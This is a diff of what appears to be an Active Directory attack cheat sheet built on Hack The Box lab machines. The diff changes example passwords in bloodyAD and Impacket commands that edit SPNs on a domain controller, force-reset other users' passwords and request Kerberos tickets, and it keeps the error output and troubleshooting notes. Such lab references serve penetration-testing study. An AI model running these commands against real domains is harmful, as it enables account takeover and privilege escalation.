@@ -863,12 +863,12 @@ $ bloodyAD --host $dc -d $domain -u $username -p $password msldap addspn $new_DN
 ```
 
 ```
-$ bloodyAD --host DC01.pirate.htb -d pirate.htb -u a.white_adm -p 0xdf0xdf. msldap delspn "CN=WEB01,CN=COMPUTERS,DC=PIRATE,DC=HTB" "HTTP/WEB01.pirate.htb"
+$ bloodyAD --host DC01.pirate.htb -d pirate.htb -u a.white_adm -p P@ssw0rd msldap delspn "CN=WEB01,CN=COMPUTERS,DC=PIRATE,DC=HTB" "HTTP/WEB01.pirate.htb"
 SPN removed!
 ```
 
 ```
-$ bloodyAD --host DC01.pirate.htb -d pirate.htb -u a.white_adm -p 0xdf0xdf. msldap addspn "CN=DC01,OU=DOMAIN CONTROLLERS,DC=PIRATE,DC=HTB" "HTTP/WEB01.pirate.htb"
+$ bloodyAD --host DC01.pirate.htb -d pirate.htb -u a.white_adm -p P@ssw0rd msldap addspn "CN=DC01,OU=DOMAIN CONTROLLERS,DC=PIRATE,DC=HTB" "HTTP/WEB01.pirate.htb"
 SPN added!
 ```
 
@@ -1096,9 +1096,9 @@ Members of privileged groups have `adminCount: 1`. SDProp resets their DACL ever
 A password reset can work and the logon still fail with `KDC_ERR_CLIENT_REVOKED`, when the account is in a group that blocks it (Protected Users or a custom policy). Look for a group you can [remove](#remove-a-member) it from.
 
 ```
-$ bloodyAD -d rustykey.htb --host dc.rustykey.htb -u 'IT-COMPUTER3$' -p 'Rusty88!' -k set password gg.anderson '0xdf0xdf.'
+$ bloodyAD -d rustykey.htb --host dc.rustykey.htb -u 'IT-COMPUTER3$' -p 'Rusty88!' -k set password gg.anderson 'P@ssw0rd'
 [+] Password changed successfully!
-$ getTGT.py 'rustykey.htb/gg.anderson:0xdf0xdf.'
+$ getTGT.py 'rustykey.htb/gg.anderson:P@ssw0rd'
 Impacket v0.12.0 - Copyright Fortra, LLC and its affiliated companies 
 
 Kerberos SessionError: KDC_ERR_CLIENT_REVOKED(Clients credentials have been revoked)
@@ -1109,7 +1109,7 @@ Kerberos SessionError: KDC_ERR_CLIENT_REVOKED(Clients credentials have been revo
 If the password was changed recently, the domain policy blocks another change. Use [Shadow Credentials](#shadow-credentials) instead.
 
 ```
-$ KRB5CCNAME=Haze-IT-Backup\$.ccache bloodyAD --host dc01.haze.htb -d haze.htb -u 'Haze-IT-Backup$' -k set password edward.martin '0xdf0xdf!!!'
+$ KRB5CCNAME=Haze-IT-Backup\$.ccache bloodyAD --host dc01.haze.htb -d haze.htb -u 'Haze-IT-Backup$' -k set password edward.martin 'P@ssw0rd'
 Traceback (most recent call last):
 ...[snip]...
 msldap.commons.exceptions.LDAPModifyException: 
